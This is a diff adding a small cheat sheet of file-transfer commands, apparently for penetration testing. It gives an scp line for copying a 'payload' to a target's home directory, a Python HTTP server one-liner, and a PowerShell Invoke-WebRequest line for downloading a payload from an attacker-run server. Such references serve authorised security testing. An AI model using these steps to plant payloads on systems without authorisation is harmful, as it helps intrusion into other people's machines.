@@ -1,0 +1,10 @@
+% file-transfer, file, transfer, upload, download
+
+# Transferring payload via SCP in home directory
+scp <file> <host>@<ipAddressofTarget>:~/
+
+# Starting Python3 Web server
+python3 -m http.server <lport>
+
+# PowerShell - Download payload
+Invoke-WebRequest -Uri "http://<host_ip>:<webserver_port>/<file>" -OutFile "<OutFile>"
